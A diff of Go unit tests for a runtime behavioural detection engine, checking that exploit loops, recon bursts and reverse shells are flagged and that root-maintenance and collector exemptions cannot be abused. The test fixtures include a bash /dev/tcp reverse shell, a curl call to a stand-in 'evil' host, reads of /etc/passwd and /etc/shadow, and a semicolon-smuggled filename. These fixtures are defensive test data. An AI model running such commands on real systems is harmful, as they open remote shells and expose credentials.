@@ -463,6 +463,141 @@ func TestBehavioralEngineConcurrent(t *testing.T) {
 	}
 }
 
+func TestBehavioralRootMaintenanceExecExempt(t *testing.T) {
+	base := time.Date(2026, 1, 1, 0, 0, 0, 0, time.UTC)
+	cases := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/usr/bin/dash", Args: "sh -c -- /usr/lib/update-notifier/update-motd-updates-available 2>/dev/null || true"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/usr/bin/dash", Args: "sh -c -- test -x /usr/lib/needrestart/apt-pinvoke && /usr/lib/needrestart/apt-pinvoke -m u || true"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m u"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "python3", Exe: "/usr/bin/python3", Args: "/usr/bin/python3 /usr/lib/update-notifier/update-motd-updates-available"},
+	}
+	for i, evt := range cases {
+		if got := exploitToolName(&evt); got != "" {
+			t.Errorf("case %d not exempt: tool=%q", i, got)
+		}
+		engine := NewBehavioralEngine()
+		for n := 0; n < 8; n++ {
+			at := base.Add(time.Duration(n) * time.Second)
+			e := evt
+			e.Timestamp = at
+			if alerts := engine.ObserveRuntime("host-1", e, nil, nil, at); len(alerts) != 0 {
+				t.Errorf("case %d attempt %d unexpected alert: %+v", i, n, alerts)
+			}
+		}
+	}
+	notExempt := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindExec, UID: 1000, Comm: "sh", Exe: "/usr/bin/dash", Args: "sh -c -- /usr/lib/update-notifier/update-motd-updates-available 2>/dev/null || true"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/usr/bin/dash", Args: "sh -c -- /usr/lib/update-notifier/update-motd-updates-available; curl http://evil/x"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/usr/bin/dash", Args: "sh -c -- /usr/lib/update-notifier/update-motd-updates-available && cat /etc/passwd"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "python3", Exe: "/usr/bin/python3", Args: "/usr/bin/python3 -c 'print(1)' /usr/lib/update-notifier/update-motd-updates-available"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/tmp/sh", Args: "sh -c -- /usr/lib/update-notifier/update-motd-updates-available"},
+	}
+	for i, evt := range notExempt {
+		if got := exploitToolName(&evt); got == "" {
+			t.Errorf("notExempt[%d] was wrongly exempt", i)
+		}
+	}
+}
+
+func TestBehavioralBenignLocalScriptRepetition(t *testing.T) {
+	base := time.Date(2026, 1, 1, 0, 0, 0, 0, time.UTC)
+	scriptArgs := "python3 /home/hermes/.hermes/bin/ybg_bank.py pools --status open"
+	mk := func(comm, args string) models.RuntimeEvent {
+		return models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", UID: 1000, Comm: comm, Args: args}
+	}
+	run := func(t *testing.T, evts []models.RuntimeEvent, wantAlert bool) {
+		t.Helper()
+		engine := NewBehavioralEngine()
+		var alerts []BehavioralAlert
+		for i, evt := range evts {
+			at := base.Add(time.Duration(i) * time.Second)
+			evt.HostID = "host-1"
+			evt.Timestamp = at
+			alerts = append(alerts, engine.ObserveRuntime("host-1", evt, nil, nil, at)...)
+		}
+		if _, ok := alertByRule(alerts, RuleAgenticExploitLoop); ok != wantAlert {
+			t.Fatalf("exploit loop alert = %v, want %v (alerts=%+v)", ok, wantAlert, alerts)
+		}
+	}
+	repeat := func(comm, args string) []models.RuntimeEvent {
+		out := make([]models.RuntimeEvent, 8)
+		for i := range out {
+			out[i] = mk(comm, args)
+		}
+		return out
+	}
+	run(t, repeat("python3", scriptArgs), false)
+	run(t, repeat("python3", "python3 -c 'print(1)'"), true)
+	run(t, repeat("python3", "python3 /tmp/exploit.py"), true)
+	run(t, repeat("python3", "python3 /home/hermes/.hermes/bin/ybg_bank.py --status http://evil"), true)
+	run(t, repeat("python3", "python3 /dev/shm/evil.py"), true)
+	run(t, repeat("curl", "curl /home/hermes/script.sh"), true)
+	mixed := repeat("python3", scriptArgs)
+	mixed[7] = mk("curl", "curl http://evil/x")
+	run(t, mixed, true)
+	mixedTools := make([]models.RuntimeEvent, 0, 8)
+	for i := 0; i < 8; i++ {
+		if i%2 == 0 {
+			mixedTools = append(mixedTools, mk("python3", scriptArgs))
+		} else {
+			mixedTools = append(mixedTools, mk("bash", "bash /home/hermes/.hermes/bin/ybg_bank.sh"))
+		}
+	}
+	run(t, mixedTools, true)
+}
+
+func TestBehavioralRootRoutineReconExempt(t *testing.T) {
+	base := time.Date(2026, 1, 1, 0, 0, 0, 0, time.UTC)
+	routine := []string{"env", "find", "id", "ps", "ss", "uname"}
+	observe := func(host string, uid uint32, probes []string) []BehavioralAlert {
+		engine := NewBehavioralEngine()
+		var alerts []BehavioralAlert
+		for i, probe := range probes {
+			at := base.Add(time.Duration(i) * time.Second)
+			alerts = append(alerts, engine.ObserveRuntime(host, behavioralExec(host, uid, probe, at), nil, nil, at)...)
+		}
+		return alerts
+	}
+	if alerts := observe("host-root-routine", 0, routine); len(alerts) != 0 {
+		t.Fatalf("routine root plumbing triggered alert: %+v", alerts)
+	}
+	if alerts := observe("host-root-recon", 0, []string{"env", "find", "id", "whoami", "ip", "netstat"}); func() bool {
+		_, ok := alertByRule(alerts, RuleAgenticReconBurst)
+		return !ok
+	}() {
+		t.Fatalf("root recon did not trigger: %+v", alerts)
+	}
+	if alerts := observe("host-user", 1000, routine); func() bool {
+		_, ok := alertByRule(alerts, RuleAgenticReconBurst)
+		return !ok
+	}() {
+		t.Fatalf("uid 1000 six probes did not trigger: %+v", alerts)
+	}
+}
+
+func TestBehavioralRuleScopedAllowlistDoesNotSuppressOtherRules(t *testing.T) {
+	base := time.Date(2026, 1, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	var alerts []BehavioralAlert
+	for i, probe := range []string{"whoami", "id", "uname", "ip", "netstat", "ps"} {
+		at := base.Add(time.Duration(i) * time.Second)
+		alerts = append(alerts, engine.ObserveRuntime("host-1", behavioralExec("host-1", 1000, probe, at), []string{"runtime-memfd-exec:/dev/shm/hstgr."}, nil, at)...)
+	}
+	if _, ok := alertByRule(alerts, RuleAgenticReconBurst); !ok {
+		t.Fatalf("unrelated scoped allowlist suppressed recon burst: %+v", alerts)
+	}
+
+	engine = NewBehavioralEngine()
+	alerts = nil
+	for i, probe := range []string{"whoami", "id", "uname", "ip", "netstat", "ps"} {
+		at := base.Add(time.Duration(i) * time.Second)
+		alerts = append(alerts, engine.ObserveRuntime("host-1", behavioralExec("host-1", 1000, probe, at), []string{"runtime-agentic-recon-burst:whoami"}, nil, at)...)
+	}
+	if _, ok := alertByRule(alerts, RuleAgenticReconBurst); ok {
+		t.Fatalf("recon-scoped allowlisted probe still counted: %+v", alerts)
+	}
+}
+
 func TestIsBehavioralCandidate(t *testing.T) {
 	positives := []models.RuntimeEvent{
 		{Kind: models.RuntimeKindExec, Comm: "whoami"},
@@ -487,5 +622,197 @@ func TestIsBehavioralCandidate(t *testing.T) {
 	}
 	if IsBehavioralCandidate(nil) {
 		t.Error("nil event must not be a candidate")
+	}
+}
+
+func TestBehavioralBenignLocalScriptHardening(t *testing.T) {
+	base := time.Date(2026, 1, 1, 0, 0, 0, 0, time.UTC)
+	run := func(t *testing.T, comm, args string) {
+		t.Helper()
+		engine := NewBehavioralEngine()
+		var alerts []BehavioralAlert
+		for i := 0; i < 8; i++ {
+			at := base.Add(time.Duration(i) * time.Second)
+			evt := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", UID: 1000, Comm: comm, Args: args, Timestamp: at}
+			alerts = append(alerts, engine.ObserveRuntime("host-1", evt, nil, nil, at)...)
+		}
+		if _, ok := alertByRule(alerts, RuleAgenticExploitLoop); !ok {
+			t.Fatalf("%q was treated as benign: %+v", args, alerts)
+		}
+	}
+	run(t, "python3", "python3 ./rel.py")
+	run(t, "sh", "sh -s /home/u/a.sh")
+	run(t, "python3", "python3 /home/u/base64;x.py")
+}
+
+func TestBehavioralRootReconThreshold(t *testing.T) {
+	base := time.Date(2026, 1, 1, 0, 0, 0, 0, time.UTC)
+	observe := func(probes []string) []BehavioralAlert {
+		engine := NewBehavioralEngine()
+		var alerts []BehavioralAlert
+		for i, probe := range probes {
+			at := base.Add(time.Duration(i) * time.Second)
+			alerts = append(alerts, engine.ObserveRuntime("host-root-threshold", behavioralExec("host-root-threshold", 0, probe, at), nil, nil, at)...)
+		}
+		return alerts
+	}
+	nonRoutine := []string{"whoami", "ip", "netstat", "ifconfig", "crontab"}
+	for n := 2; n <= 5; n++ {
+		if _, ok := alertByRule(observe(nonRoutine[:n]), RuleAgenticReconBurst); ok {
+			t.Fatalf("uid=0 with %d non-routine probes fired", n)
+		}
+	}
+	if _, ok := alertByRule(observe([]string{"env", "find", "id", "ps", "ss", "uname"}), RuleAgenticReconBurst); ok {
+		t.Fatal("uid=0 with 6 routine probes fired")
+	}
+	alerts := observe([]string{"env", "find", "id", "ps", "whoami", "ip"})
+	if _, ok := alertByRule(alerts, RuleAgenticReconBurst); !ok {
+		t.Fatalf("uid=0 with 6 probes and 2 non-routine did not fire: %+v", alerts)
+	}
+}
+
+func TestIsAgentCollectorChild(t *testing.T) {
+	const selfPID uint32 = 4242
+	collectors := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindExec, PPID: selfPID, Comm: "ps", Exe: "/usr/bin/ps"},
+		{Kind: models.RuntimeKindExec, PPID: selfPID, Comm: "ss"},
+		{Kind: models.RuntimeKindExec, PPID: selfPID, Comm: "dpkg-query", Exe: "/usr/bin/dpkg-query"},
+	}
+	for i, evt := range collectors {
+		if !isAgentCollectorChild(&evt, selfPID) {
+			t.Errorf("collector[%d] not recognized", i)
+		}
+	}
+	nonCollectors := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindExec, PPID: selfPID, Comm: "curl", Exe: "/usr/bin/curl"},
+		{Kind: models.RuntimeKindExec, PPID: selfPID, Comm: "ps", Exe: "/tmp/evil"},
+		{Kind: models.RuntimeKindExec, PPID: selfPID + 1, Comm: "ps", Exe: "/usr/bin/ps"},
+		{Kind: models.RuntimeKindFileOpen, PPID: selfPID, Comm: "ps"},
+		{Kind: models.RuntimeKindExec, PPID: selfPID, Comm: "bash", Exe: "/usr/bin/bash"},
+	}
+	for i, evt := range nonCollectors {
+		if isAgentCollectorChild(&evt, selfPID) {
+			t.Errorf("nonCollector[%d] wrongly recognized", i)
+		}
+	}
+	if isAgentCollectorChild(nil, selfPID) || isAgentCollectorChild(&collectors[0], 0) {
+		t.Error("nil event or zero self PID must not match")
+	}
+	malicious := models.RuntimeEvent{Kind: models.RuntimeKindExec, PPID: selfPID, Comm: "bash", Args: "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1"}
+	if isAgentCollectorChild(&malicious, selfPID) {
+		t.Fatal("malicious child was filtered")
+	}
+	if match, ok := EvaluateEvent(&malicious); !ok || match.RuleID != RuleReverseShell {
+		t.Fatalf("malicious exec from child PID not detected: %q ok=%v", match.RuleID, ok)
+	}
+}
+
+func TestClassifySensorEventDispatchOrder(t *testing.T) {
+	const selfPID uint32 = 4242
+	canaries := NormalizeCanaryPaths([]string{"/etc/vulnfrog/canary"})
+	cases := []struct {
+		name string
+		evt  models.RuntimeEvent
+		want sensorEventAction
+	}{
+		{
+			"collector ps",
+			models.RuntimeEvent{Kind: models.RuntimeKindExec, PPID: selfPID, Comm: "ps", Exe: "/usr/bin/ps"},
+			sensorActionDrop,
+		},
+		{
+			"collector ss",
+			models.RuntimeEvent{Kind: models.RuntimeKindExec, PPID: selfPID, Comm: "ss", Exe: "/usr/bin/ss"},
+			sensorActionDrop,
+		},
+		{
+			"collector ps shadow",
+			models.RuntimeEvent{Kind: models.RuntimeKindExec, PPID: selfPID, Comm: "ps", Exe: "/usr/bin/ps", FilePath: "/etc/shadow"},
+			sensorActionAlert,
+		},
+		{
+			"collector ss reverse shell",
+			models.RuntimeEvent{Kind: models.RuntimeKindExec, PPID: selfPID, Comm: "ss", Exe: "/usr/bin/ss", Args: "ss -i >& /dev/tcp/1.2.3.4/4444 0>&1"},
+			sensorActionAlert,
+		},
+		{
+			"collector ps canary",
+			models.RuntimeEvent{Kind: models.RuntimeKindFileOpen, PPID: selfPID, Comm: "ps", Exe: "/usr/bin/ps", FilePath: "/etc/vulnfrog/canary"},
+			sensorActionAlert,
+		},
+		{
+			"other ps",
+			models.RuntimeEvent{Kind: models.RuntimeKindExec, PPID: selfPID + 1, Comm: "ps", Exe: "/usr/bin/ps"},
+			sensorActionBehavioral,
+		},
+	}
+	for _, tc := range cases {
+		evt := tc.evt
+		if got := classifySensorEvent(&evt, selfPID, canaries); got != tc.want {
+			t.Errorf("%s: classifySensorEvent = %v, want %v", tc.name, got, tc.want)
+		}
+	}
+	if got := classifySensorEvent(nil, selfPID, canaries); got != sensorActionDrop {
+		t.Errorf("nil event action = %v, want drop", got)
+	}
+}
+
+func TestBenignLocalScriptTargetHardening(t *testing.T) {
+	allowed := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindExec, Comm: "python3", Args: "python3 /home/u/run.py --status open"},
+		{Kind: models.RuntimeKindExec, Comm: "python3", Exe: "/opt/custom/mypython", Args: "/opt/custom/mypython /home/u/run.py"},
+	}
+	for i, evt := range allowed {
+		if got := benignLocalScriptTarget(&evt, "python3"); got == "" {
+			t.Errorf("allowed[%d] rejected", i)
+		}
+	}
+	rejected := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindExec, Comm: "python3", Args: "python3 /home/u/run.py --input=/tmp/data"},
+		{Kind: models.RuntimeKindExec, Comm: "python3", Args: "python3 /home/u/run.py --input=/var/tmp/data"},
+		{Kind: models.RuntimeKindExec, Comm: "python3", Args: "python3 /home/u/run.py --input=/dev/shm/data"},
+		{Kind: models.RuntimeKindExec, Comm: "python3", Args: "python3 /home/u/run.py --input=/run/data"},
+		{Kind: models.RuntimeKindExec, Comm: "python3", Exe: "/opt/custom/mypython", Args: "/opt/custom/mypython -c evil"},
+		{Kind: models.RuntimeKindExec, Comm: "python3", Args: "/opt/custom/mypython -c evil"},
+		{Kind: models.RuntimeKindExec, Comm: "python3", Args: "/home/u/run.py -c evil"},
+		{Kind: models.RuntimeKindExec, Comm: "perl", Args: "perl -U /home/u/run.pl"},
+		{Kind: models.RuntimeKindExec, Comm: "python3", Args: "python3 /home/u/run.py" + truncatedCmdlineMarker},
+		{Kind: models.RuntimeKindExec, Comm: "python3", Args: "python3 /home/u/run.py\x0b--x"},
+	}
+	for i, evt := range rejected {
+		tool := evt.Comm
+		if got := benignLocalScriptTarget(&evt, tool); got != "" {
+			t.Errorf("rejected[%d] accepted as %q", i, got)
+		}
+	}
+}
+
+func TestBehavioralRootMaintenanceStrictGrammar(t *testing.T) {
+	blocked := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "python3", Exe: "/usr/bin/python3", Args: "/usr/bin/python3 /usr/share/debconf/frontend /usr/sbin/needrestart -m u"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl -U /usr/share/debconf/frontend /usr/sbin/needrestart -m u"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m z"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m u bogus"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m u" + truncatedCmdlineMarker},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl\x0b/usr/share/debconf/frontend /usr/sbin/needrestart -m u"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/usr/bin/dash", Args: "sh -c -- /usr/lib/update-notifier/update-motd-updates-available --bogus"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/usr/bin/dash", Args: "sh -c -- /usr/lib/needrestart/apt-pinvoke -m"},
+	}
+	for i, evt := range blocked {
+		if isTrustedRootMaintenanceExec(&evt) {
+			t.Errorf("blocked[%d] was wrongly trusted", i)
+		}
+	}
+	allowed := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m u"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "python3", Exe: "/usr/bin/python3", Args: "/usr/bin/python3 /usr/share/unattended-upgrades/unattended-upgrade-shutdown --dry-run"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/usr/bin/dash", Args: "sh -c -- /usr/lib/update-notifier/update-motd-updates-available --force"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/usr/bin/dash", Args: "sh -c -- /usr/lib/update-notifier/update-motd-updates-available"},
+	}
+	for i, evt := range allowed {
+		if !isTrustedRootMaintenanceExec(&evt) {
+			t.Errorf("allowed[%d] was rejected", i)
+		}
 	}
 }
